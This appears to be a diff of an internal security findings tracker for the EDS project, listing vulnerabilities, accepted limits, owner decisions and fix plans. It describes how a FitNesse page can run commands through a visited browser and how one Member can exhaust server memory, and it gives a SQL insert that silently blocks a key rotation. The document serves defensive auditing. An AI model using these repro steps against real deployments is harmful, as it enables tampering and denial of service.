+| OPS4-3 | Medium | Partly (fa5e8549, aa4c4c1d); rest: TOPIC6-6 | Accept | stone help masterkey tells every stone to run masterkey generate --next; each gets a different next MasterKey and all but one lock at the take-over |
+| R6-BBOX-11 | Low | Open **2026-12-10:** and what the ceiling does not count: R9-FEAT-1. | Owner decision | The storage ceiling does not know the disk: the default of 250 GiB is above a small volume, and PostgreSQL then fails everything |
+| GATE-1 | Low | Open **2026-12-10:** the date it names is today. | Fix if cheap | Grype's vulnerability database may be too old for the next gate runs: the one in use is of 2026-12-05 (3 days old on 2026-12-08) and Grype's default maximum age is 5 days (not verified), so after about 2026-12-10 every Grype scan of the SBOM step (Maven, Rune's npm, the images and Tolk) may refuse offline and fail the DoD, a failure which is no finding |
+| OPS3-2 | Low | Partly (e96ce24a); rest: OPS4-5 | Accept | FitNesse's replace responder writes pages without authentication despite the secure-write marks; COMMAND_PATTERN injection survives the lock-down |
+| T2-2 | Low | Partly (53e543f0); rest: see details | Accept | ScriptsProxyTest checks four fixed files and narrow URL forms, and does not check the value of --noproxy |
+| TOPIC6-3 | Low | Partly (aa4c4c1d); rest: NEW-10 | Accept | 'readable only by its user' does not give the mode or the owner the container needs |
+| R5-BBOX-13 / R8-BBOX-10 | Info | Open | Accept | The scripts eds.sh and `stone` build JSON by string concatenation: an account name with a quote or backslash breaks the request |
+
+Accepted (a limit which is written down, by design, or accepted by the owner or by the small-group lens):
+
+| ID | Severity | Why | Title | Where |
+|---|---|---|---|---|
+| F4-2 | Medium | Accepted (small groups: developer tooling only). parked fix 5c81a19e | FitNesse started by eds.sh: while the developer's browser holds the login, any web page can save a page with a COMMAND_PATTERN and run it, so a page visited in that browser runs commands as the developer | eds.sh:1116 (`-a` Basic login); eds-testing/plugins.properties (`saveData`, `test` on); RUNNING.md:1648 |
+| OPS-2 | Low | Accepted (small groups: operations, parked) **2026-12-10:** found again (the runroot under /tmp without a check of the owner; `clean` runs `podman system reset`, R9-OPS-6). | eds.sh and container-store.sh do not check the ownership or mode of what they use in /tmp | accessories/podman/container-store.sh, eds.sh |
+| OPS-3 / R6-BBOX-13 | Low | Accepted (small groups: operations, parked) **2026-12-10:** found again (the log holds the claim code of a new stone). | eds.sh creates the logs directory and log files readable by other users; eds.env mode is neither set nor checked | eds.sh (logs directory), accessories/podman/logs |
+| OPS-4 / R6-CRYPTO-16 / R6-BBOX-15 / R8-BBOX-5 | Low | Accepted (small groups: operations, parked) **2026-12-10:** found again. | Container hardening is minimal (default capabilities, writable root file system, writable jar, unpinned base image, no process-level flags) | accessories/podman/Containerfile |
+| OPS-5 / R2-OPS-8 / R5-BBOX-6 / R5-BBOX-7 | Low | Accepted (small groups: build tooling only; the Go scan exists since 2026-12-08, its findings in the Go standard library only block from Go 1.26.9) **2026-12-10:** found again; the CI part is R9-OPS-2; this host builds Tolk with go1.26.8, so the record of the Go standard library does not fail. | Supply chain gaps: no Maven wrapper checksum, unverified Node download, CI actions not pinned, no toolchain line for Go; the Tolk binaries are scanned by `./eds.sh build --sbom` and the findings of the Go standard library are recorded, not failing, while the Go which builds them is older than 1.26.9 | .github/workflows/build.yml, eds-cli/go.mod, mvnw, eds.sh (`sbomChecks`), accessories/sbom-record.sh |
+| OPS4-4 | Low | Accepted (small groups: operations, parked) **2026-12-10:**  **2026-12-11 (T8):** the stones view has a hint which covers trusting everybody (0.0.0.0/0); no rule.. | stone check reports [OK] for trusted-proxy lists which trust everybody or every process of the host (0.0.0.0/0, ::/0, ::ffff:127.0.0.1, own address) | accessories/podman/stone:1179-1204 trustsThisHost; SourceFilter start warning |
+| OPS4-5 | Low | Accepted (small groups: developer tooling only) | FitNesse's saveAccount responder writes a password file into eds-testing/ without the login; the lock-down list and eds.sh's check don't cover it | eds-testing/plugins.properties:9; eds.sh:1092 |
+| NEW-5 | Low | Accepted (small groups: operations, parked) | The stone script's apiUrl with an IPv6 bind address builds an invalid URL (no brackets) | accessories/podman/stone:150-164 (bindAddress, localAddress, apiUrl) |
+| NEW-10 | Low | Accepted (small groups: operations, parked) | stone check does not test the owner of masterkey.next: a copy owned by another user is unreadable in the container and the stone runs without a next source | accessories/podman/stone:1188-1193 (check); eds-core/.../managers/MasterKeyManager.java:269-281 |
+| R6-BBOX-4 / R8-BBOX-2 | Low | Accepted (small groups: operations; the owner may raise it: for a family stone with no one watching, one flag closes it) **2026-12-10:** found again. | No supervision of the container: a crash or an OOM kill leaves the stone down until somebody notices | accessories/podman/stone :1328 (`podman run -d`, no `--restart`, no `--health-on-failure`), :1564-1570 (unit: `Type=oneshot`, `RemainAfterExit=yes`, `Restart=on-failure` only retries the start); Containerfile HEALTHCHECK marks unhealthy, nothing acts on it |
+| R6-BBOX-10 / R8-BBOX-3 | Low | Accepted (small groups: operations; documentation and templates only; regression of 703ce1c1) | The proxy templates add no HSTS header, although RUNNING.md and SECURITY.md say the proxy adds it | accessories/podman/stone helpProxy (nginx: no `add_header`, port 80 does `return 301`; Caddy: no `header Strict-Transport-Security`); SecureTransport (HSTS only when `request.isSSL()`); RUNNING.md :1193; SECURITY.md :403 |
+| OPS4-7 | Info | Accepted (small groups: operations, parked) | The scripts strip every blank from an operator-chosen claim code; the stone trims only, so a code with an inner space can't be claimed with masterkey load | accessories/podman/stone:1685; eds.sh:1247; ClaimCode.java:253 |
+| OPS4-10 | Info | Accepted (small groups: build tooling, parked) | The image build can't work offline: --no-cache and apk upgrade --no-cache need the Alpine mirrors, and nothing says so | eds.sh:311; accessories/podman/Containerfile:35 |
+| OPS4-11 | Info | Accepted (small groups: build tooling only) | The CVE suppressions of .grype.yaml no longer match anything, so they can't be told from live ones | .grype.yaml |
+| TOPIC6-6 / R6-CRYPTO-6 | Info | Accepted (small groups: several stones on one database, operations, parked) **2026-12-10:**  **2026-12-11 (T8):** the stones view hints at the cause; no rule.. | Nothing tells the operator early that a stone has a different next source | accessories/podman/stone:1175-1181 (stone check); MasterKeyManager.java:365-370 (refreshVersions); StatusManager.java:286-287 |
+| R6-HTTP-14 | Info | Accepted (small groups: operations; the deployment (TLS in the stone or at a proxy) is undecided) **2026-12-10:** the certificate is not checked for its dates either: R9-HTTP-7 (a). | The TLS certificate is read at the start only, and a vanished WebSocket client stays present for five minutes | application.properties :67-69 (`quarkus.http.ssl.certificate.files`, no `certificate.reload-period`), `quarkus.http.idle-timeout=5M`; SocketEndpoint (no ping / pong) |
+| R6-BBOX-17 | Info | Accepted (small groups: operations; the name is the stone's own (`STONE_NAME`)) | `stone start` removes any stopped container with the container name | accessories/podman/stone :1318 (`podman rm "${name}"`, no label check) |
+| GATE-2 | Info | Accepted (small groups: build tooling only; proposal, the owner may overrule) | The gate tools of 2026-12-08 (the flow step, the SBOM record) were tested on this machine only: not under bash 3.2 or BSD `sort` (macOS), not through shellcheck, and the SBOM step (`--sbom`) has not run end to end since the record was added; the complete `./eds.sh build --test` with the flow step ran green in gate E (2026-12-09); a few small leftovers | accessories/test/flow-gate.sh; eds.sh (`flowStep`, `sbomChecks`); accessories/sbom-record.sh |
+
+### Documents
+
+Found on 2026-12-10:
+
+| ID | Severity | Relevance | Checked | Title |
+|---|---|---|---|---|
+| R9-DOC-1 / R6-BBOX-9 / R8-BBOX-7 | Medium | Owner decision | checked twice | The README promises more than the stone does: "sees only ciphertext", "every row is sealed", "the MasterKey source, removed after start", "scanned in every build" |
+| R9-DOC-2 | Low | Fix if cheap (the TOLK.md part is closed by T0; open: SECURITY.md, PASSPHRASE.md, RUNE.md, README) | reviewer | Sentences of the design documents which the code contradicts, and status lines which say "done" of the clients |
+
+### The website (repository `eds-website`)
+
+Found on 2026-12-10:
+
+| ID | Severity | Relevance | Checked | Title |
+|---|---|---|---|---|
+| R9-WEB-1 | Info | For the launch of 2.0 | checked twice | The website is the page for the day EDS 2.0 is final: what must be true on that day for it to speak the truth |
+| R9-WEB-3 | Info | Fix if cheap | checked twice | Small items of the website |
+
+## Owner decisions waiting
+
+Nothing here is decided; until the owner decides, the safest minimal behaviour stays (`ITERATIONS.md`, section 9).
+
+**New, from 2026-12-10**
+
+- **R9-DATA-1 and R9-HTTP-1 after their design review** (2026-12-10; both tickets are in `accessories/design/tickets/round9/`). R9-DATA-1: the three native-query parameters of the login lock (`CommonDao.beginAttempt`) are not reached by the direct binding: bind them with an explicit type (proposed), or accept it as covered by the JVM in UTC. R9-HTTP-1: a factory can not see a file of `quarkus.config.locations`: add a check at the start which refuses to start when the policy says disabled and the plain port would open (proposed), or answer 426, or write the exception down.
+- **The socket (R9-HTTP-5).** R9-HTTP-4 is fixed. A cap of the connections of one Member, which R5-HTTP-11 left open?
+- **The time zone (R9-DATA-1).** UTC for the JVM and the JDBC binding changes what existing development databases hold by the zone's offset; before go-live this costs nothing. Decide before the model is frozen.
+- **Decided 2026-12-10: Tolk's three tasks** (files, monitoring, configuring; R9-TOLK-9). Tolk works with neither rooms nor chambers nor features, only with the regular files which are saved. Open under it: is the code outside the tasks taken out or parked; how a file command names where a file lies, as files are stored in rooms; which settings Tolk sets and which it only explains; which checks of configuration it makes.
+- **Open design: end-to-end encryption in Tolk.** There is none yet. Until there is, Tolk refuses a chamber and its files (R9-E2E-1), and the questions of R9-E2E-3 (how a device knows that a room is a chamber) and R9-E2E-4 are its input.
+- **Decided 2026-12-10: Rune and Tolk are proofs of concept**, and the website is the page for the day 2.0 is final.
+- **A chamber flag on the Circle (R9-E2E-6; proposed by the owner, 2026-12-10).** E2E.md says the variant is chosen at creation and stays, but the stone neither knows nor keeps it. A sealed, unchangeable column would let the stone keep the rule, refuse clear content and clients which do not know chambers, and tell Tolk to stay out. It is a schema change, so it is decided before the model is frozen. It does not answer how a new device knows against a stone which lies (R9-E2E-3).
+- **A chamber against a changed stone (R9-E2E-4).** SECURITY.md gives that protection to Tolk alone. With Tolk out of chambers until it has a design: say "not protected" for 2.0, or plan a Rune which is not served by the stone it talks to (a packaged app, a Rune from another origin)?
+- **What a chamber promises (R9-E2E-2, R9-E2E-3, R9-E2E-5).** Two questions: (b) where does a device learn that a room is a chamber so that the stone can not take it away (the invitation and device links, the vault, a signature of the administrator), or is "a device which has seen it" the written limit; (c) is a key change at every removal a promise (then no front end may remove without it) or a best effort (then E2E.md and TOLK.md say so).
+- **`eds_keys` (R9-CRYPTO-1).** Seal it (a schema change, before go-live), raise an alarm only, or accept it as one more thing a database writer can do and correct SECURITY.md :538.
+- **Status keys (R9-AUTHZ-2).** The Stone Administrator only, as the documents say, or any administrator, as the code does?
+- **What the ceiling counts (R9-FEAT-1).** A limit of Circles per Member, or the wrapped keys counted as stored bytes, or accepted for a group who know each other.
+- **Tolk and a script (R9-TOLK-4).** Does an act which can not be undone need `--yes` where nobody can be asked?
+- **The first account from Rune (R9-RUNE-8).** A field for the claim code in Rune, or the first step stays with Tolk and the scripts.
+- **The README's promise (R9-DOC-1, with R6-BBOX-9).** The sentence with its bounds, or as it stands with a pointer to SECURITY.md.
+- **What a release is (R9-OPS-5).** The JAR, the image, the Tolk binaries; where they are published; whether they are signed.
+
+**Carried over** (as written before 2026-12-10; "now" is the behaviour of the tree, "parked" is what `iteration/round-2` would bring)
+
+**Access and accounts**
+- Readiness while the stone is locked: report not ready? Now: ready is answered as before (R2-HTTP-7).
+- The public OpenAPI document (INPUT-10; the anonymous `/version` tells no database, bd227413). Now: answered to anybody.
+- Claim rule: only a login and the MasterKey request claim a fresh stone. Now: so; test stones keep the open claim?
+- Passphrase estimator: false refusals near the floors (measured on the estimator of Wave 2 over 20000 samples: 3.2 % of random 15-letter lower-case passphrases at the 64-bit floor, 43 % of random 22-character alphanumerics at the 128-bit MasterKey bar, against 1.6 % and 12 % before it; generated keys pass; EntropyVerifierTest holds the bounds); dense scripts priced at 10 bits a symbol. Accept?
+- The account recovery code is replaced at every passphrase change (now). Ask for a code after login when an account has none?
+- Sessions of at most a week, renaming the Stone Administrator's account, the German "Stein-Administrator".
+
+**Limits and defaults**
+- Trusted proxies. Now: none (every client behind a proxy is one source, with one share of the passphrase places, one login delay per name and one share of the body places: HTTP4-2). Build a precise mechanism (a socket file only the proxy may open, or a secret header), or keep `local` as the scripts' default?
+- `*` in `eds.cors.value`. Now: refused (origins only). Confirm.
+- The login delay never refuses (00b80d9b): it applies to the answers of failed attempts only, after the passphrase is checked. A brute-force lock per source (parked) gives many sources more guesses, and neighbours behind one NAT lock together. Parallel guessers are not slowed by the delay (`AVAIL-2R`, accepted for 2.0).
+- Stream pace floor 32 KiB/s and the body limits (now constants: 10 s grace, 32 body places per source, one heap budget; parked: size classes with 64 KiB and 60 s for large bodies). Settings or constants? A JSON body over 64 KiB must arrive within about 70 s (16 MiB inline needs about 2.2 Mbit/s). The default for slow links, and a hint of the setting in the 408 text (R5-HTTP-9): recommendation: the hint now, the number with the limits topic. **Decided (Q14, 2026-12-06): the floor stays 32 KiB/s; only the hint in the 408 text is to come (R5-HTTP-9).**
+- Fair shares of stream places are best effort, many accounts and addresses still win (HTTP4-4); the header read deadline is not possible with the current Vert.x (BLACKBOX4-9; the proxy templates mitigate). **Decided (Q15, 2026-12-06): both are accepted as documented limits for 2.0.**
+- Feature entries: parked limits of 2000 entries a day, 500 events a day, 60 track points an hour per Member. Now: none. Defaults right?
+- Download tokens. Now: bound to the live Session. Enough, or a key per token (schema change)?
+- Delete of a Circle while writes are in flight. Now: answered busy after the lock timeout (3 s), "try again"; it is no longer a deadlock with a copy. Mark the Circle as being deleted instead?
+- Tolk and the name rule (NAMES-CHAMBER-1). Now: Tolk checks the dot rule only, also in chambers; Rune and the stone share the vector file `name-vectors.txt`. Take over the whole rule in Tolk, or leave it?
+- READ Members can't remove their own entries of a WRITE kind (author rule, now). Allow removal but not change?
+- Calendar: parked, the kind decides who an event is about; now Rune reads the "For" list (AUTHZ4-2). Should a call event need `activity`?
+- CSP `connect-src https:` of Rune (WEB-4) and HSTS includeSubDomains/preload.
+- FitNesse: the parked guard needs javac and jar at its start; the replace, symlink, publish, importAndView and instruction responders are removed there. `TOLK_ALLOW_HTTP` naming.
+- Tolk and a plain-http stone not on the loopback: passphrase and frames go through the environment's proxy (T2-1). Answered 2026-12-07: name the proxy in the warning and document NO_PROXY; the transport is not changed (reduced, not fixed).
+
+**Accepted residues to confirm**
+- Rows moved under a non-folder before 96ff101f stay hidden and keep their target undeletable; no repair (TOPIC1-4; 2.0 not live). Revisit if such a database must be kept.
+- A Session whose lookup checksum was made with the old MasterKey but whose crypto was sealed with the new one is left to expire (T3-1; written as decided in `PLAN.md` by the topic-3 fix, not by the owner).
+- One row which fails its seal holds off the MasterKey take-over until it is repaired (R2-DATA-8; the round-3 reviewers called it as designed).
+- A database writer can put an older valid row back (a removed Member's, a lower trust level), delete rows and restore an older database (R5-CRYPTO-1). SECURITY.md lists it as a limit. Recommendation: accept, and write it down fully; a freshness counter would be a schema change before go-live.
+
+**Added by round 8**
+- Feature rules (R8-FEAT-5). A kind with `keep: member` is replaced by its author whatever `change` and `remove` say. Which rule wins? (R8-FEAT-8, entries of a kind a replaced declaration dropped, is Accepted as a written limit in cce255e5; an option only: let the author or the Administrators remove such an entry, about 10 lines, no model change.)
+- Pending invitations (AUTH-6, round 8). Now: a pending invitation outlives the demotion or removal of its issuer (a removal only until the rotation completes), and a Circle Administrator can't list or revoke pending invitations. Reopen? A schema change (the inviter on the grant) is decided before go-live; dropping every pending grant of the Circle on a removal or demotion needs none.
+
+**Design work waiting** (from the backlog, each its own topic)
+- The body-slot design (HTTP4-1, HTTP4-2): the parked F1 variant is reviewed; proposed instead (2026-12-02): the simpler topic "Simple source-independent limits on slow bodies and downloads" (Summary).
+- Early detection of a next MasterKey source which differs from the database's (TOPIC6-6) and the owner of `masterkey.next` in `stone check` (NEW-10).
+- Values written behind the take-over by request paths (NEW-6, NEW-7).
+- The skeleton migration of existing stones (parked: an operator restart with `EDS_RESEAL_ON_START`; automatic?).
+- Old rows under a non-folder in the sanity check; `eds_status_keys.label`, `eds_attempts` and `invited_by` unsealed.
+- The invitation answer could carry its expiry time (RUNE4-8); a per-room entry quota for Rune; a start warning of `SourceFilter` for wide ranges.
+- Operations: Go toolchain advisories (R2-OPS-8), a CI check for unused CVE suppressions, the untested Caddy template, release automation, CodeQL/Semgrep/OSV.
+- Rune's administration page lacks the new settings (invitation limits, entries per Member).
+- Old test-only suppressions (`findsecbugs:PATH_TRAVERSAL_IN` in ManagementBeanMasterKeyTest) to rework.
+- Mixed-version stone pairs (new seals and feature declarations against old stones) before go-live.
+
+## Parked work
+
+Kept as it was written. The branch `iteration/round-2` is not in the checkout this file was written on (2026-12-10: `feature/refactor` and `master` only), so nothing below was read again.
+
+`iteration/round-2` (head 905537bb; the streams end at 1b97d719, its own commits since 572d3580: `git log feature/refactor..iteration/round-2`) holds the fixes of round 4 by four streams, each reviewed by a reviewer who did not write it and corrected after the review. Verification of the combined tree (2026-12-02): **red**. FitNesseSuiteIT 1 wrong of 932 (EDS.API), TwoStonesIT fails at "the connection authenticates", SonarQube 39 new violations (new coverage 95.9 %); eds-core 2081 tests and the PostgreSQL tests green. So nothing of it is merged; it is to be taken over topic by topic (cherry-pick per topic, then the topic's own review and verification).
+
+| Stream | Main commits | Review fixes | Round-4 findings it addresses |
+|---|---|---|---|
+| F1: HTTP bodies, stream places, TLS, contract answers | 78d4315d, 18362feb, afe48f34, b9699f1f (merge 04e89f95) | fa65b8d9 | HTTP4-1 to HTTP4-8, OPS4-2, DATA4-5, BLACKBOX4-1, BLACKBOX4-4, BLACKBOX4-5, BLACKBOX4-9 (proxy part), BLACKBOX4-10, BLACKBOX4-12 |
+| F2: names, estimator, skeleton | 14d3e6b6, ed39641d, 2fb76ffa, a482c823, c4a0a635, 22649cb9, ba33ad4a (merge 097fbda5) | e6ea413c, d6e6f09e | AUTHZ4-3 to AUTHZ4-7, AUTHZ4-10, BLACKBOX4-2, BLACKBOX4-6, BLACKBOX4-7, OPS4-6, OPS4-7, RUNE4-5 |
+| F3: locks, attempts, seals, calendar, invitation limits | 58710626, 1c3e4c85, 8d034fb8, 42796025, 61d72185, 057bde81, 57d7c494, cf472813 (merge 1b97d719) | 03e009c1, 217864b7 | AUTHZ4-1, AUTHZ4-2, CRYPTO4-1, DATA4-1 to DATA4-4, DATA4-6, BLACKBOX4-3, BLACKBOX4-8, RUNE4-1 (event cap), RUNE4-7 (per-Member cap) |
+| F4: Rune, Tolk, operations, documents | 33abc91d, 642dd87c, d0b7ecbd, 1aa1271b, 547a3dba, d9235b94, 770ae229 | 1eb1433e, 6b0dc415, b211b314, 217ce0ee, 88b1093b, 5c81a19e, 988b01bf | AUTHZ4-8, AUTHZ4-9, RUNE4-1, RUNE4-2 (notice only), RUNE4-3, RUNE4-4, RUNE4-6, RUNE4-8, OPS4-1, OPS4-3 (fingerprint), OPS4-4, OPS4-5, OPS4-8 to OPS4-11, CRYPTO4-2, CRYPTO4-3, BLACKBOX4-11 |
+
+The estimator part of F2 (14d3e6b6, e6ea413c: AUTHZ4-5, BLACKBOX4-2, BLACKBOX3-5, OPS4-6, AUTHZ4-6, CLI-5, and the estimate of AUTHZ4-10) was applied to `feature/refactor` by hand in Wave 2 with the machine rule for a binary MasterKey source of 4ef8a923, e64cdaa5, cce255e5 kept; its Tolk side with it; those rows left the file. DATA4-4, OPS4-1, OPS4-2/HTTP4-3 (in part) and OPS4-3 (in part) were since closed in `feature/refactor` by topics 1, 2, 5 and 6, on their own simpler fixes; their parked commits are superseded. BLACKBOX4-4 (18362feb) and the start messages of BLACKBOX4-12 (afe48f34) were taken from it into `feature/refactor` as `5061745d` and `9d6f051d` (2026-12-03).
+
+The stream reviews found 29 findings in the parked code (F1-1 to F1-5, F2-1 to F2-9, F3-1 to F3-8, F4-1 to F4-7). 28 were fixed by the review-fix commits above, **none of which was reviewed again**; F2-6 is open there (existing rows keep their old `name_lower`, so a name with a mapped look-alike can't log in until the stone is restarted with `EDS_RESEAL_ON_START`; no automatic migration). Ten of them describe a flaw which exists in `feature/refactor` (some in a worse form) and are carried by a row here: F1-1 (HTTP4-1), F2-5 (BLACKBOX4-6, BLACKBOX4-7), F3-1 (AUTH-7, fixed), F3-2 (AUTH-2), F4-1 (RUNE4-1), F4-2 (own row), F4-3 (own row; related RUNE4-6), F4-4 (own row), F4-5 (AUTHZ4-8), and the empty passphrase file of F4-7 (AUTHZ4-9). F4-2 to F4-4 were triaged on 2026-12-03 from the F4 review of 770ae229; F4-6 and the rest of F4-7 concern code which exists only on `iteration/round-2` (the proxy check of `stone check`, Tolk's `--passing` notice and the Windows owner check), and F4-1 and F4-5 are the parked fixes' own gaps in rows which already exist. The others came with the streams' own code. d6e6f09e reports one failure of PostgresPeersListenTest which passed when run alone (a flaky test, not analysed).
+
+## Known limits
+
+Documented limits, not defects; each is written in the document named, and the row named carries what is still open about it.
+
+- **Many sources share out the places.** The passphrase places, the login delay and the pre-AUTH sockets are shared by source: a botnet or an IPv6 range of many /64 still takes every place, and everybody behind one NAT or behind an untrusted proxy is one source. `SECURITY.md`, "The cost of a passphrase, and unknown names" (AVAIL-2R, AVAIL-3).
+- **Fair shares of the stream places are best effort.** Shares by source first, then by Member; many sources each holding a place keep everyone else's streams out. Accepted (Q15, 2026-12-06). `SECURITY.md`, "Places of the streams"; `RUNNING.md` (stream limits and "The limits which stay") name it (HTTP4-4).
+- **No header read deadline.** The HTTP layer of Vert.x has none, and there is no limit of the connections open at once; a client which trickles its headers keeps a connection until the idle timeout. `SECURITY.md`, "Safe defaults of the server", "Slow and idle connections"; the proxy in front absorbs it (BLACKBOX4-9, AVAIL-4).
+- **DNS rebinding of a MasterKey source.** The name checked for a public address is resolved again at the connection. `SECURITY.md`, "The MasterKey source". Re-found in round 6 (R6-CRYPTO-7): the reviewer wants the connection to use the address which was checked.
+- **Look-alikes which the table does not hold** (small capitals, two-letter pairs such as `rn` and `m`, accents, thousands of other Unicode pairs) are different names; names which differ only in `i`, `l`, `1`, `|`, `o`, `0` clash by design. `SECURITY.md`, "Names, invitations and Circle Administrators" (Wave 2 increment 12, names).
+- **The clipboard.** Rune empties a copied recovery code when the dialog closes and after a minute, but a clipboard history or manager may keep it, and a page without the focus can't write the clipboard (the browser refuses), so a tab in the background is emptied only when it gets the focus again. `RUNE.md`, the account recovery code; the focus case is written only in `secret-clipboard.ts` (RUNE3-5, AUTHZ4-8).
+- **Peers channel.** The CPU of reading the notifications of a flood is the database's and the stone's. `SECURITY.md`, "Several stones on one database".
+- **Two changes of one account at the same moment** answer the second with 401 "Cannot authenticate" though its passphrase was right when checked; a retry with the passphrase now in force works. Accepted (owner, 2026-12-07). `SECURITY.md`, "Accepted limits, gathered" (R8-DATA-4).
+- **Claims held by a database session** stop the rotations and the sanity job until the owner ends that session; the stone only counts and tells. `SECURITY.md`, "Several stones on one database" (PEER-2).
+- **An old MasterKey source kept as the main one** after a replacement, on a database whose holder marked the new version as next again, is used. `SECURITY.md`, "Replacing the MasterKey"; `RUNNING.md` says to remove the old source.
+- **Rows put back, rows deleted, an older database restored.** A database writer can replay an older valid row with its seal, delete rows and restore an older database; the seals bind a row to its id, not to its age. `SECURITY.md`, "What a database writer can still do" (R5-CRYPTO-1, which holds the owner question of a freshness counter).
+- **The Tolk agent** serves any process of the same user, as `ssh-agent` does. `TOLK.md` (CLI-6).
+- **What the database shows without the MasterKey** (names of chambers aside, sizes). `SECURITY.md`, "What the stone still sees" (CRYPTO-8).
+- **Display names are not unique** (owner decision: not unique, never empty, plain text). `SECURITY.md`, "Names, invitations and Circle Administrators": every client shows the account name beside the display name (INPUT-8).
+- **What is set or installed after a commit.** A setting is applied to this stone, and a MasterKey installed by a first setup is kept, only when the transaction has committed (an undo of the install after a rollback). What is left, the first four in `SECURITY.md` (Settings): a commit of unknown outcome (Narayana `UNKNOWN`; heuristic outcomes count as committed) leaves this stone's settings stale until the next reload and locks a key of a first setup; two stones can apply two changes of one setting in the other order (it needs a stall of the committing thread longer than a peer round trip, and only the Stone Administrator changes settings); a repeat request of the same administrator for the old value in the microseconds between the commit and the apply is judged unchanged; a first claim which races a rolled-back one can end locked with a success answer (one MasterKey request puts it right); a commit failure after the undo in `loadMasterKey` surfaces as an exception of the start, with the key locked.
+- **A rotation can be put off by a long write.** The end of a rotation of a Circle Secret does not wait for a write which still holds the retiring secret: it answers "more", waits 5 s and tries again (four gaps in a round), then the hour tries it later (at the next request of a Trustee; a restart forgets the wait); a write in flight at the start delays the end by at most its own length (up to the transaction timeout of 3600 s), no other write waits for the end. A Circle stuck on an earlier FAILED object sleeps about 20 s per hourly attempt. `PLAN.md` (the end of a rotation), `RUNNING.md`.
+- **Logins of one account at the same moment may leave a few sessions more than the limit** (k such logins: up to k-1 more) until the next login brings it back. `PLAN.md` (Sessions), `SECURITY.md`, `RUNNING.md`.
+
+## Details
+
+The rows of 2026-12-10 in full, then the rows carried over which are open or partly fixed. An accepted row has its line in the Overview only; how it is reproduced and what would close it is in the file as it was (`git show 374ac663:accessories/design/FINDINGS.md`).
+
+### The rows of 2026-12-10
+
+#### R9-DATA-1: A sealed time which falls in the hour the clock of the JVM skips in spring is stored an hour later than it was sealed: the Circle or Member row then fails its own seal
+
+- Severity: Medium; traced by the reviewer
+- Scope: The stone; relevance: Fix first (proposal)
+- Where: CircleEntity.java:165-181 (`rotate_circle_key_due`), MemberEntity.java:439-466 (`invitation_expire`); Utilities.newDate (UTC wall clock as LocalDateTime); accessories/podman/Containerfile:34 and eds.sh:987 (`TZ=Europe/Berlin`), stone:1574 (the time zone of the host); no `hibernate.jdbc.time_zone` and no `user.timezone` anywhere
+- What: The seal is made over the `LocalDateTime` of the entity; Hibernate binds it as `Timestamp.valueOf(...)` in the time zone of the JVM. A value which reads 02:00 to 02:59 on the last Sunday of March does not exist in a zone with summer time and is stored as 03:xx, so the stored value is not the sealed one and every later load fails `RowSealListener.check`. Without any attacker: a Trustee removed or leaving, a rotation asked for, a Circle made or an invitation issued so that the time written is in that hour (UTC read as local). The Circle answers INTEGRITY_ERROR to all its Trustees (and at their logins), a false tamper alarm is counted, and the rotation which the removal asked for cannot run, until the operator starts once with `EDS_RESEAL_ON_START`. The unsealed times (session expiry, `added`) shift by an hour in the same window.
+- Reproduction: The reviewer bound `2027-03-28T02:30` on H2 2.4.240 with `-Duser.timezone=Europe/Berlin`: stored and read back as 03:30; with UTC it is kept. The whole way through a seal was not run.
+- To close it: `hibernate.jdbc.time_zone=UTC` for both persistence units (or the direct java.time binding), and the JVM in UTC (`-Duser.timezone=UTC`; no `TZ` in the image). A test which seals and reloads a time of the skipped hour in a zone with summer time.
+
+#### R9-CRYPTO-1: `eds_keys` is not sealed and decides whether a rotation which is due starts: one row written by a database writer keeps a removed Trustee's Circle Secret in use, with no seal failing and nothing counted
+
+- Severity: Medium; read in the code again by the coordinator
+- Scope: The stone; relevance: Owner decision
+- Where: RotationManager.begin :132-153; RotationDao.findKey; KeyEntity (no seal; eds-schema.sql :344-355); RotationBean.rotateOnce (a null rotation ends without a line); SECURITY.md :538
+- What: `begin()` answers "nothing to do" when the newest ACTIVE row of `eds_keys` is not the key the Trustee's request unwrapped, or when a RETIRING row exists which is not the handoff's previous key. A database writer inserts one row (`status` ACTIVE or RETIRING) and the rotation which the sealed due date demands never starts; the claim is granted each time, so `ClaimWatch` reports nothing overdue. New content stays under the secret the removed Trustee knows. SECURITY.md says "Someone with the database cannot null the date a removed Trustee's Circle Secret is due to be rotated"; the date is sealed, its effect is not. The end state is that of the accepted replay of an old row (R5-CRYPTO-1) and of the held claim (PEER-2), but this way needs no old copy and is invisible.
+- Reproduction: Not run. Remove a Trustee, `INSERT INTO eds_keys(circle_id, algorithm, status) VALUES (<circle>, 'AES_GCM_256', 'RETIRING')`, use the Circle: no rotation, no alarm.
+- To close it: Seal `eds_keys` (id, Circle, algorithm, status), or at least raise the row alarm and an ERROR when a Circle whose rotation is due has key rows which disagree with the sealed Trustee rows; else write it into SECURITY.md, "What a database writer can still do", and correct the sentence of :538.
+
+#### R9-HTTP-1: `EDS_INSECURE_REQUESTS=disabled` closes the plain port only when it is given as a system property or in the environment
+
+- Severity: Medium; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: eds-quarkus PlainHttpSelection.java :58-62 (`System.getProperty`, `System.getenv` only); TransportPolicy; SECURITY.md :461, RUNNING.md (the table of the properties)
+- What: The config source which tells the HTTP layer `disabled` reads the system property and the process environment only. A stone which gets the value from another Quarkus config source (a `.env` file beside the JAR, `application.properties` in `config/`) keeps the plain port open, while the transport policy, which reads the configuration, takes `disabled` as "no redirect": plain HTTP is then answered as it is. The container (an env file of Podman) is not affected.
+- Reproduction: Not run (read in PlainHttpSelection by the coordinator, in TransportPolicy by the reviewer).
+- Step done (ticket T8, 2026-12-11): a hint only in the stones view; no rule.
+- To close it: Read the choice through the configuration in both places, or refuse to start when the two disagree.
+
+#### R9-HTTP-5: Nothing bounds the authenticated socket connections of one Member or what they hold unsent together: one Member can fill the heap
+
+- Severity: Medium; plausible: the logic was traced, the effect not shown
+- Scope: The stone; relevance: Fix if cheap
+- Where: SocketHub.java :134 (`MAX_PENDING_SENT`, 32 Mi characters a connection), :179 (`clients`: no cap per Member, Session or stone), :1497-1504
+- What: A Member with READ in one Circle opens N connections, joins, asks with LIST and GET until each backlog is just under its limit and never reads: N times 32 to 64 MB of heap, so 20 to 40 connections fill 1 to 2 GB. `application.properties` says connections are unbounded by design ("the proxy bounds them"), but a limit by address in the proxy does not bound this memory. The open part of R5-HTTP-11 (no limit of connections per Member after AUTH), with its cost.
+- Reproduction: Not run.
+- To close it: A cap of connections per Member or Session (8 to 16) and one budget of the stone for the characters waiting to be sent, as `BodyGate` has for request bodies.
+
